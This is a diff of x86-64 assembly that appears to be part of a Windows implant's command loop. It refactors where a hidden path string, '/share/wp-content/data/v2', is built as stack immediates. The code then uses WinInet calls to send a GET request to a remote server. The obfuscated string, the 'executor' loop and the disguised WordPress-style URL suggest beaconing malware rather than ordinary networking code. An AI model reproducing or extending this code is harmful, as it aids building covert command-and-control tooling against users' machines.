@@ -173,6 +173,16 @@ internet_open:
     jz executor_exit
     mov r14, rax
 
+init_get_path:
+    mov rax, 0x772f65726168732f
+    mov [rbp - 1024], rax
+    mov rax, 0x6e65746e6f632d70
+    mov [rbp - 1016], rax
+    mov rax, 0x762f617461642f74
+    mov [rbp - 1008], rax
+    mov ax, 0x0032
+    mov word ptr [rbp - 1000], ax
+
 executor_loop:
     mov rax, 0x7FFE0008
     mov eax, dword ptr [rax]
@@ -215,17 +225,9 @@ internet_connect:
 open_get_request:
     mov eax, 0x00544547
     mov dword ptr [rbp - 320], eax
-    lea rdx, [rbp - 320]
 
-    mov rax, 0x772f65726168732f
-    mov [rbp - 1024], rax
-    mov rax, 0x6e65746e6f632d70
-    mov [rbp - 1016], rax
-    mov rax, 0x762f617461642f74
-    mov [rbp - 1008], rax
-    mov ax, 0x0000000000000032
-    mov word ptr [rbp - 1000], ax
     lea r8, [rbp - 1024]
+    lea rdx, [rbp - 320]
 
     mov rcx, r15
     xor r9, r9
